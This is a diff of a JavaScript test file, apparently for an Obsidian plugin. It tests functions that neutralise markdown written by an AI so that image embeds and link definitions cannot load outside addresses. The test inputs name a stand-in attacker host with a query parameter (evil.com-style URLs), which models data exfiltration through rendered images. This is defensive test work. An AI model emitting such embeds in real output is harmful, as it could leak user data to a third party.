@@ -419,7 +419,7 @@ test('a web wiki embed is written as text, never as a link a "!" can turn into a
   const old = 'x ![[https://u.example/a.png]] y';
   assert.equal(guard(old, old), old);
   const { neutralizeAiMarkdown } = loadSource(`export * from './ai/markdown-neutralize';`, { obsidian: {} });
-  assert.equal(neutralizeAiMarkdown('![[https://evil.example/?q=P|alt]]'), `${ESC}[https://evil.example/?q=P|alt]]`);
+  assert.equal(neutralizeAiMarkdown('![[https://evil.example/?q=P|alt]]'), '[alt](https://evil.example/?q=P)', 'a plain one is a link');
   assert.equal(neutralizeAiMarkdown('!![[https://evil.example/?q=P]]', { topicCard: true }), `!${ESC}[https://evil.example/?q=P]]`);
   assert.equal(neutralizeAiMarkdown('![[note.png]] ![[a b|300]]'), '![[note.png]] ![[a b|300]]');
 });
@@ -470,19 +470,19 @@ test('a definition line the old text holds whole, with an address on it, stays i
   assert.equal(swap(`A\n\n${def}`, 'A2\n\n[r]:'), 'A2\n\n[r]\\:\n\nB', 'no address on the line');
 });
 
-test('an edit after a `]:` is made when something other than a list, quote or callout mark stands before the `[` on its line', () => {
-  const swap = (old, find, put) => {
-    const at = old.indexOf(find);
-    return guardEditedRange(old.slice(0, at) + put + old.slice(at + find.length), at, at + put.length, new Set(), old);
-  };
-  const a = 'x [a]: https://u.example/a.png';
-  assert.equal(swap(a, 'a.png', 'b.png'), a.replace('a.png', 'b.png'));
-  const b = 'text word [a]: https://u.example/a.png\nlast';
-  assert.equal(swap(b, 'last', 'end'), b.replace('last', 'end'));
-  for (const line of ['[a]: https://u.example/a.png', '> [a]: https://u.example/a.png', '- [a]: https://u.example/a.png', '> [!note] [a]: https://u.example/a.png'.replace('> [!note] ', '> ')])
-    assert.equal(swap(line, 'a.png', 'b.png'), null, line);
-  // Making it one (the text before the `[` deleted) is judged as a definition again.
-  assert.equal(swap(a, 'x ', ''), null);
+test('an edit that completes a link definition is refused, whatever stands before its label', () => {
+  for (const label of ['a\\[b', '^n]: [r']) {
+    const old = `![p][${label === '^n]: [r' ? 'r' : label}]\n\n[${label}] ${BAD}\n`;
+    const at = old.indexOf(`] ${BAD}`) + 1;
+    assert.equal(guardEditedRange(`${old.slice(0, at)}:${old.slice(at)}`, at, at + 1, new Set(), old), null, label);
+  }
+});
+
+test('an unclosed ( or [ an edit puts after a user web embed is refused', () => {
+  const old = 'x ![[https://u.example/a.png]] y';
+  const at = old.indexOf(' y');
+  for (const put of [`(${BAD} "(")`, `(<${BAD}(>)`, `[${BAD}`])
+    assert.equal(guardEditedRange(old.slice(0, at) + put + old.slice(at), at, at + put.length, new Set(), old), null, put);
 });
 
 test('an empty `![[]]` is written as text: Obsidian reads its target on to a later `]]`', () => {
